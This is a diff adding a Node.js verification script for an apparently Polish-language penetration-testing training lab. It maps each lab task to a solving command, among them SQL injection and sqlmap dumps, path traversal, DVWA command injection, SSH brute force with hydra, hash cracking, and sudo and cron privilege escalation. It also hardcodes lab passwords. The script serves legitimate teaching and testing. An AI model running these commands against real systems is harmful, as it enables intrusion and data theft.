@@ -1,0 +1,99 @@
+'use strict';
+// Sprawdza na żywym labie, że każde zadanie da się rozwiązać. Użycie: node test/verify-rooms.js (lab musi działać).
+const { execFileSync } = require('child_process');
+const { PATHS } = require('../lab/content');
+const { Lab } = require('../lab/orchestrator');
+
+const lab = new Lab();
+const IP = lab.readSession().targetIp;
+const W = '/usr/share/wordlists/dirb/common.txt';
+const U = `http://${IP}:8000`;
+const as = (user, cmd) => `ssh_as ${user} ${JSON.stringify(cmd).replace(/\$/g, '\\$')}`;
+const SOLVE = {
+  'linux.kto': as('kursant', 'whoami'),
+  'linux.ukryty': as('kursant', 'cat .ukryta_flaga'),
+  'linux.grep': as('kursant', 'grep token logi/access.log'),
+  'linux.linie': as('kursant', 'wc -l < logi/access.log'),
+  'linux.find': as('kursant', "cat $(find . -name '*.key')"),
+  'linux.chmod': as('kursant', 'chmod u+r dokumenty/zamkniety.txt && cat dokumenty/zamkniety.txt'),
+  'siec.interfejs': "ip -4 -o addr | grep 192.168.104",
+  'siec.ttl': `ping -c 1 ${IP}`,
+  'siec.maska': 'echo $((2**8))',
+  'siec.ssh': 'grep -w ^ssh /etc/services',
+  'siec.nc': `echo key | nc -w 3 ${IP} 1337`,
+  'ruch.port': `curl -sO ftp://${IP}/ruch.pcap; tcpdump -r ruch.pcap -nn 2>/dev/null`,
+  'ruch.login': 'tcpdump -r ruch.pcap -A 2>/dev/null | grep -a login=',
+  'ruch.haslo': 'tcpdump -r ruch.pcap -A 2>/dev/null | grep -a haslo=',
+  'nmap.sn': 'nmap -h | grep -i "ping scan"',
+  'nmap.ile': `nmap -p- ${IP} | grep -c "/tcp *open"`,
+  'nmap.ftp': `nmap -sV -p21 ${IP}`,
+  'nmap.wysoki': `nc -w 3 ${IP} 31337`,
+  'ftp.user': `curl -sv ftp://${IP}/ 2>&1 | grep USER`,
+  'ftp.flaga': `curl -s ftp://${IP}/flaga.txt`,
+  'ftp.notatka': `curl -s ftp://${IP}/notatka_it.txt`,
+  'smb.udzial': `smbclient -L //${IP} -N 2>&1`,
+  'smb.grupa': `rpcclient -U "" -N ${IP} -c lsaquery`,
+  'smb.flaga': `smbclient //${IP}/publiczny -N -c 'get flaga.txt -' 2>/dev/null`,
+  'msf.szukaj': `msfconsole -q -x "help search; exit" 2>&1 | grep -i usage`,
+  'msf.opcja': `msfconsole -q -x "use auxiliary/scanner/ftp/ftp_anonymous; show options; exit" 2>&1 | grep -A8 '^Module options'`,
+  'msf.modul': `msfconsole -q -x "use auxiliary/scanner/ftp/ftp_anonymous; set RHOSTS ${IP}; run; info; exit" 2>&1 | grep -q 'Anonymous Read' && echo auxiliary/scanner/ftp/ftp_anonymous`,
+  'http.server': `curl -sI ${U}/`,
+  'http.zrodlo': `curl -s ${U}/`,
+  'http.naglowek': `curl -sI ${U}/`,
+  'enum.robots': `curl -s ${U}$(curl -s ${U}/robots.txt | awk '/Disallow/{print $2}')`,
+  'enum.katalog': `gobuster dir -q -u ${U}/ -w ${W}`,
+  'enum.haslo': `curl -s ${U}/backup/config.bak`,
+  'sesje.cookie': `curl -s -b rola=admin ${U}/panel`,
+  'sesje.idor': `curl -s '${U}/profil?id=0'`,
+  'pliki.passwd': `curl -s '${U}/pliki?nazwa=../../../etc/passwd' | grep ^root`,
+  'pliki.sekret': `curl -s '${U}/pliki?nazwa=../sekret.txt'`,
+  'sqli.login': `curl -s --data-urlencode "login=' OR 1=1 -- " -d haslo=x ${U}/login`,
+  'sqli.tabela': `sqlmap -u '${U}/produkt?id=1' --batch --flush-session --technique=BEU --tables`,
+  'sqli.flaga': `sqlmap -u '${U}/produkt?id=1' --batch --technique=BEU --dump -T sekrety`,
+  'dvwa.admin': 'dvwa_login',
+  'dvwa.flaga': `dvwa_login >/dev/null; curl -s -b /tmp/j --data-urlencode 'ip=127.0.0.1; cat /var/www/flag.txt' -d Submit=Submit http://${IP}/vulnerabilities/exec/`,
+  'dvwa.gordon': `dvwa_login >/dev/null; curl -s -b /tmp/j -G http://${IP}/vulnerabilities/sqli/ --data-urlencode "id=1' UNION SELECT user, password FROM users -- " -d Submit=Submit | grep -oP "gordonb<br />Surname: \\K[0-9a-f]{32}" | head -1 | sed 's/^/gordonb:/' > g.txt; john --format=raw-md5 --wordlist=/usr/share/john/password.lst g.txt >/dev/null 2>&1; john --show --format=raw-md5 g.txt`,
+  'krypto.b64': `curl -s ftp://${IP}/wiadomosc.b64 | base64 -d`,
+  'krypto.md5': 'echo -n test | md5sum | cut -d" " -f1 | tr -d "\\n" | wc -c',
+  'krypto.odwr': 'echo "hash: nie da sie zdekodowac"',
+  'john.marek': `curl -sO ftp://${IP}/hash_marek.txt; curl -sO ftp://${IP}/hasla.txt; john --format=raw-md5 --wordlist=hasla.txt hash_marek.txt >/dev/null 2>&1; john --show --format=raw-md5 hash_marek.txt`,
+  'hydra.haslo': `hydra -I -l anna -P hasla.txt -t 4 ssh://${IP} 2>/dev/null`,
+  'hydra.raport': as('anna', 'cat raport.txt'),
+  'sudo.co': as('stazysta', 'sudo -n -l'),
+  'sudo.flaga': as('stazysta', 'sudo -n find /root -name flaga_sudo.txt -exec cat {} +'),
+  'suid.ktory': as('stazysta', 'find / -perm -4000 -type f 2>/dev/null'),
+  'suid.flaga': as('stazysta', 'koder /root/flaga_suid.txt | base64 -d'),
+  'cron.skrypt': as('stazysta', 'cat /etc/cron.d/pa-kopie'),
+  'cron.flaga': as('stazysta', "echo 'cp /root/flaga_cron.txt /tmp/f; chmod 644 /tmp/f' >> /opt/kopie/backup.sh; for i in $(seq 1 75); do [ -r /tmp/f ] && break; sleep 1; done; cat /tmp/f"),
+};
+const PASS = { kursant: 'kursant', anna: 'sunshine', stazysta: 'Stazysta2026' };
+const prelude = `
+export PATH="$PATH:/usr/sbin"
+cd "$(mktemp -d)"
+ssh_as() {
+  printf '#!/bin/sh\\necho "$PA_PASS"\\n' > ask; chmod +x ask
+  case $1 in ${Object.entries(PASS).map(([u, p]) => `${u}) P='${p}';;`).join(' ')} esac
+  PA_PASS=$P SSH_ASKPASS=$PWD/ask SSH_ASKPASS_REQUIRE=force ssh -q -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null $1@${IP} "$2" </dev/null
+}
+dvwa_login() {
+  rm -f /tmp/j; t=$(curl -s -c /tmp/j http://${IP}/login.php | grep -oP "user_token. value=.\\K[0-9a-f]+")
+  curl -s -c /tmp/j -b /tmp/j -o /dev/null -w 'haslo=password %{redirect_url}\\n' -d "username=admin&password=password&Login=Login&user_token=$t" http://${IP}/login.php
+  sed -i 's/impossible$/low/' /tmp/j
+}
+`;
+const tasks = PATHS.flatMap((p) => p.rooms.flatMap((r) => r.tasks));
+const only = process.argv[2];
+const script = prelude + tasks.filter((t) => !only || t.id.startsWith(only))
+  .map((t) => `printf '\\n@@${t.id}\\n'\n( ${SOLVE[t.id] || 'echo BRAK_ROZWIAZANIA'} ) 2>&1 </dev/null`).join('\n') + '\ntrue\n';
+const out = execFileSync(lab.limaBin(), ['shell', '--workdir', '/', 'pa-lab-attacker', 'bash', '-l', '-s'], { input: script, maxBuffer: 1 << 26 }).toString();
+const results = Object.fromEntries(out.split(/^@@/m).slice(1).map((b) => [b.slice(0, b.indexOf('\n')), b.slice(b.indexOf('\n') + 1)]));
+let bad = 0;
+const expected = tasks.filter((t) => !only || t.id.startsWith(only));
+for (const t of expected) if (!(t.id in results)) { bad++; console.log(`✗ ${t.id} (brak wyniku)`); }
+for (const t of tasks) {
+  if (!(t.id in results)) continue;
+  const ok = t.answers.some((a) => results[t.id].toLowerCase().includes(a.trim().toLowerCase()));
+  if (!ok) { bad++; console.log(`✗ ${t.id} (oczekiwano ${t.answers[0]})\n${results[t.id].slice(-600)}`); }
+}
+console.log(`${expected.length - bad}/${expected.length} zadań rozwiązywalnych`);
+process.exit(bad ? 1 : 0);
